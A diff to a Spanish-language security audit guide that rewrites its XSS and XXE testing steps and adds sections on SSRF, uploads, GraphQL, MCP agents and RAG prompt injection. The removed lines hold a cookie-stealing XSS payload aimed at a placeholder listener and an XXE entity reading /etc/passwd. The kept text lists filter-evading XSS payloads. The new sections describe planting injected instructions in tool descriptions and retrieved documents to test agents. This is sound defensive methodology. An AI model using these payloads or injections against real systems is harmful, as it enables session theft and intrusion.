@@ -36,6 +36,11 @@ CONFIRMADO-POR-CÓDIGO exige ruta estática completa; falta de evidencia es PEND
 9. [Deserialización insegura](#9-deserialización-insegura)
 10. [Dependencias con vulnerabilidades conocidas](#10-dependencias-con-vulnerabilidades-conocidas)
 11. [Logging & monitoreo insuficiente](#11-logging--monitoreo-insuficiente)
+12. [SSRF](#12-ssrf)
+13. [Uploads y rutas](#13-uploads-y-rutas)
+14. [GraphQL](#14-graphql)
+15. [MCP y agentes](#15-mcp-y-agentes)
+16. [RAG y prompt injection](#16-rag-y-prompt-injection)
 
 ---
 
@@ -124,12 +129,13 @@ N filas de otro tenant").
 
 ## 5. XSS (Cross-Site Scripting)
 
-> **Confirma XSS con un navegador real, no con `curl`.** `curl` te muestra si el payload
-> aparece *reflejado* en el HTML, pero eso no es XSS — XSS es que el código se **ejecute**.
+> **Para declarar XSS REPRODUCIDO usa un navegador real.** `curl` te muestra si el
+> payload aparece *reflejado* en el HTML; esa reflexión sola no demuestra ejecución.
 > Un payload puede aparecer en la respuesta y aun así no ejecutarse (framework que lo escapa
 > al render, CSP que lo bloquea), y al revés, un XSS DOM-based ni siquiera aparece en el HTML
-> que devuelve el servidor. La única prueba válida es un navegador que corra el JS. Usa
-> Playwright/Puppeteer headless, o Claude in Chrome si lo tienes.
+> que devuelve el servidor. La reproducción requiere un navegador que corra el JS.
+> Una ruta estática completa puede ser CONFIRMADO-POR-CÓDIGO sin reproducción. Usa
+> Playwright/Puppeteer headless, o el navegador controlable disponible.
 
 **Qué probar** — en cada campo que se re-muestre (comentarios, nombre de perfil, búsqueda,
 cualquier cosa reflejada en la respuesta) y en cada sink de JS del cliente:
@@ -145,9 +151,9 @@ cualquier cosa reflejada en la respuesta) y en cada sink de JS del cliente:
   payload nunca toca el servidor, así que **solo** se ve con navegador.
 - **Payloads que evaden filtros básicos**: `<svg onload=alert(1)>`, `"><script>...`,
   `javascript:` en hrefs, variantes con mayúsculas/encoding.
-- **Robo de cookie (demostrativo)**: `<script>new Image().src='//TU-LISTENER/?c='+document.cookie</script>`
-  contra **tu propio** listener local → confirma si la sesión es robable. Si la cookie es
-  `httpOnly`, `document.cookie` NO la incluye — esa es justo la defensa.
+- **Canario inocuo**: usa `window.__antihacker_canary = 'id-de-prueba'` o un dialog
+  identificable. No leas ni transmitas cookies/tokens. La ejecución demuestra XSS;
+  el compromiso de sesión necesita evidencia adicional y no se infiere del canario.
 - **CSP**: mira el header `Content-Security-Policy`. ¿Existe? ¿Permite `unsafe-inline`? Una
   CSP estricta puede neutralizar un XSS que igual existe en el código — repórtalo como
   mitigado, no como inexistente.
@@ -184,14 +190,12 @@ autentícate como A y envía el payload por el form; en el segundo (usuario B o 
 a la vista donde se muestra y corre el mismo `page.on('dialog', ...)`. Si dispara al ver
 como B, es almacenado y REPRODUCIDO.
 
-**Confirmar** — el `dialog`/canario se disparó en el navegador, o tu listener recibió la
-cookie. Adjunta como evidencia el payload, la URL/campo, y el resultado del script (fired:
-true). En apps React el XSS suele aparecer solo por `dangerouslySetInnerHTML` o inyección en
+**Confirmar** — el `dialog`/canario se disparó en el navegador. Adjunta como evidencia
+el payload, la URL/campo y el resultado del script (fired: true). En apps React el XSS suele aparecer solo por `dangerouslySetInnerHTML` o inyección en
 `href`/`src` — búscalo en el código y confírmalo en el navegador.
 
-**Qué NO hacer** — el listener de robo de cookie apunta a *tu* endpoint de prueba local,
-nunca a un servidor externo real de exfiltración. No dejes payloads XSS almacenados
-persistidos en el target después de la prueba — bórralos al terminar.
+**Qué NO hacer** — no captures cookies, tokens ni datos personales. No dejes payloads
+XSS almacenados persistidos en el target después de la prueba — bórralos al terminar.
 
 ---
 
@@ -231,25 +235,28 @@ persistidos en el target después de la prueba — bórralos al terminar.
 - **Supabase**: ¿la `service_role key` (la que salta RLS) está en algún lado del cliente? Debe
   vivir **solo** en el servidor.
 
-**Confirmar** — la respuesta expone info interna, o el header peligroso está presente/ausente.
+**Confirmar** — demuestra la información sensible o acción no autorizada y su impacto.
+La ausencia de un header, un método habilitado o documentación pública es HARDENING
+sin una ruta de explotación sustentada. Para CORS usa un origen controlado en navegador,
+una cuenta sintética y un recurso que deba ser privado; demuestra que el origen ajeno
+puede leerlo. `Access-Control-Allow-Origin: *` con credenciales no demuestra lectura:
+los navegadores rechazan esa combinación. Revisa CSP efectiva, MIME y contexto antes
+de concluir que falta protección; un header de la respuesta HEAD puede diferir del GET.
 
 ---
 
 ## 8. XXE (XML External Entities)
 
 Aplica solo si la app **procesa XML** (SOAP, uploads XML, SVG, algunos formatos de doc).
-**Qué probar** — si hay un endpoint que parsea XML, envía:
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]>
-<r>&x;</r>
-```
-Si la respuesta incluye el contenido de `/etc/passwd` (Unix) o `C:\Windows\win.ini`
-(Windows), el parser resuelve entidades externas → REPRODUCIDO. Prueba también SSRF vía
-entidad apuntando a una URL interna.
+**Qué probar** — crea en el entorno de prueba un archivo canario con un marcador
+sin secretos y usa su URI local en una entidad externa de un XML mínimo. El target
+debe poder leer ese archivo por diseño del laboratorio. Si el marcador aparece en
+la respuesta, registra REPRODUCIDO y la ruta del parser. Para XXE ciega usa un receptor
+controlado y correlación única, con el mismo criterio de SSRF (§12).
 
-**Qué NO hacer** — no apuntes a archivos sensibles reales más allá de lo necesario para
-demostrar; `/etc/passwd` es el clásico inofensivo para probar el punto.
+**Qué NO hacer** — no leas archivos del sistema ni consultes servicios internos reales.
+No uses expansión recursiva de entidades ni documentos capaces de agotar recursos.
+Un error de XML o un timeout deja la hipótesis pendiente; no confirma XXE.
 
 ---
 
@@ -303,3 +310,119 @@ permisos de lectura y reglas/umbrales de alertas antes de concluir que falta reg
 No ver una alerta en esa muestra no demuestra ausencia de detección. Si no tienes
 visibilidad suficiente, marca PENDIENTE. Distingue deficiencias de hardening de un
 fallo de seguridad confirmado y sustenta su impacto.
+
+
+## 12. SSRF
+
+**Aplica** a fetchers de URLs, imports, previews, webhooks y conversores. Define qué
+hosts/protocolos debe alcanzar el servidor y un receptor propio autorizado.
+
+**Prueba mínima** — envía una URL con un marcador único al receptor y correlaciona
+la petición con logs del fetcher. Separa solicitudes del servidor, navegador y scanner.
+Una conexión externa permitida por diseño es el control legítimo, no SSRF confirmado.
+En laboratorio, prueba un servicio canario propio que represente un destino prohibido;
+repite con un redirect controlado y revisa resolución IPv4/IPv6, validación de cada salto
+y dirección usada en la conexión. Pruebas DNS requieren dominio/servidor propios.
+
+**Confirmar** — el fetcher cruza una frontera prohibida y el destino controlado registra
+el marcador, o el código demuestra la ruta completa y ausencia de la defensa necesaria.
+HTTP 200, longitud de respuesta o diferencias de tiempo no prueban acceso interno ni
+puertos abiertos. Sin correlación suficiente, PENDIENTE.
+
+**Límites y regresión** — no consultes metadata/credenciales de nube ni escanees redes
+internas. Cuenta redirects y reintentos en el presupuesto global. Tras corregir, verifica
+rechazo del destino canario prohibido y del redirect, y éxito del fetch permitido.
+
+## 13. Uploads y rutas
+
+**Aplica** a cargas, descargas, extracción de archivos y almacenamiento compartido.
+Prepara cuentas A/B de tenants distintos, archivos pequeños con marcadores y un
+directorio de prueba cuya raíz y contenido puedas restaurar.
+
+**Prueba mínima** — recorre upload → almacenamiento → procesamiento → descarga.
+Comprueba autorización en cada etapa; compara tipo permitido, extensión y MIME declarado
+con el contenido real. Prueba nombres/rutas manipulados y entradas de archivo comprimido
+que intenten salir de la raíz, usando únicamente canarios en el laboratorio. Revisa también
+symlinks, sobrescritura y URLs firmadas cuando existan esas funciones. Para contenido activo
+usa un canario XSS de §5, nunca un ejecutable, shell o archivo con credenciales.
+
+**Confirmar** — evidencia acceso al canario de B como A, escritura/lectura fuera de la raíz
+permitida o ejecución del canario al servir el archivo. Una extensión admitida o un upload
+200 no basta. No pruebes tamaños destructivos ni bombas de compresión.
+
+**Regresión** — el archivo legítimo se carga y descarga; A no accede al de B; nombres,
+extracción y contenido activo quedan contenidos. Verifica y registra limpieza real de
+objetos, versiones y enlaces creados; una respuesta de borrado sola no acredita limpieza.
+
+## 14. GraphQL
+
+**Aplica** cuando existe un endpoint/schema GraphQL autorizado. Obtén el esquema desde
+el código o introspección permitida y define campos, objetos y mutaciones privados.
+Usa consultas válidas para el esquema y cuentas sintéticas anónima/A/B/admin.
+
+**Prueba mínima** — compara autorización por resolver, objeto, campo y mutación, incluidas
+rutas alternativas `node`, conexiones y aliases si existen. Usa IDs conocidos de fixtures;
+no enumeres datos ajenos. Para batching, aliases y complejidad revisa primero configuración
+y coste por operación; una muestra pequeña debe caber en el presupuesto global, contando
+cada operación del batch. Nunca envíes consultas destinadas a agotar recursos.
+
+**Confirmar** — demuestra lectura/escritura de un recurso sintético privado por el rol
+incorrecto, o una ruta estática completa. Introspección, `__typename` público y batching
+aceptado no son automáticamente vulnerabilidades. Para límites, un error de esquema no
+prueba una defensa; timeout, 500, respuesta inválida o transporte fallido son PENDIENTE.
+Aceptar una profundidad concreta no demuestra ausencia total de límites ni DoS.
+
+**Regresión** — las operaciones permitidas siguen funcionando, cada ruta privada rechaza
+el rol incorrecto y el límite configurado rechaza una operación válida de prueba sin
+saturar el servicio. Conserva respuestas parciales `data`/`errors` y el contexto del resolver.
+
+## 15. MCP y agentes
+
+**Aplica** al auditar un servidor MCP o una app con herramientas. Inventaría servidores,
+comandos de arranque, transportes, versiones, manifests/descripciones, credenciales y
+permisos efectivos por herramienta. Descripciones y resultados son datos no confiables.
+
+**Primero estático** — revisa tool poisoning, nombres que puedan confundirse, cambios de
+manifest/descripción tras aprobación, validación de argumentos y separación entre tenants.
+No arranques un servidor sospechoso ni lo conectes al agente privilegiado para inspeccionarlo.
+Enumerar herramientas por stdio ejecuta el servidor y requiere alcance activo autorizado.
+
+**Prueba mínima autorizada** — usa un harness aislado sin secretos, herramientas de prueba
+con efectos inertes y egress restringido. Introduce en una descripción o resultado sintético
+una instrucción que intente llamar una herramienta fuera del permiso concedido. Registra
+la descripción/revisión, decisión del agente, llamada intentada y resultado del control
+servidor. Los límites de autorización deben comprobarse fuera del modelo.
+
+**Confirmar** — demuestra una acción fuera de permisos o una ruta completa hasta ella.
+Una frase sospechosa, regex coincidente o intención verbal del agente es una hipótesis;
+una llamada bloqueada por el servidor demuestra intento, no acción consumada. Ausencia
+de coincidencias tampoco declara el servidor limpio. No instales scanners `@latest`
+ni envíes configuraciones/descripciones a servicios externos por defecto.
+
+**Regresión** — bloquea la acción indebida, permite la herramienta legítima, comprueba
+que cambios de permisos/descripción se detectan según la política y limpia el harness.
+
+## 16. RAG y prompt injection
+
+**Aplica** a apps que incorporan documentos, páginas, mensajes o resultados de herramientas
+al contexto del modelo. Distingue acceso indebido a documentos, seguimiento de instrucciones
+no confiables y acciones ejecutadas; pueden tener causas y severidades diferentes.
+
+**Prueba mínima** — en un corpus aislado, crea un documento sintético con un marcador único
+y una instrucción inocua que contradiga la tarea; conserva un documento equivalente sin
+esa instrucción. Registra qué fragmento se recuperó, identidad/tenant, salida y llamadas
+intentadas/ejecutadas. Si no se recupera el documento, esa ejecución no prueba resistencia
+a la inyección. Compara A/B con documentos sintéticos privados y permisos conocidos;
+revisa filtros en recuperación, reranking, cachés, historial y generación de citas.
+
+**Confirmar** — observa el cruce de una política definida: documento canario de B revelado
+a A, instrucción no confiable que cambia el comportamiento prohibido o acción indebida.
+Repetir el texto al resumirlo no demuestra obediencia; una variación estilística no demuestra
+exfiltración. No atribuyas garantías a una muestra de respuestas ni a un detector heurístico.
+Registra modelo, configuración, fragmentos y variabilidad; sin trazas suficientes, PENDIENTE.
+
+**Límites y regresión** — no contamines corpus reales ni transmitas documentos privados a
+servicios de evaluación externos. Usa herramientas inertes, sin cobros/envíos reales.
+Tras corregir, verifica el caso original, una variante pertinente y una tarea legítima
+que siga recuperando/citando su documento permitido. Retira documentos y entradas de
+índices/cachés creadas por la prueba y comprueba la limpieza cuando el sistema lo permita.
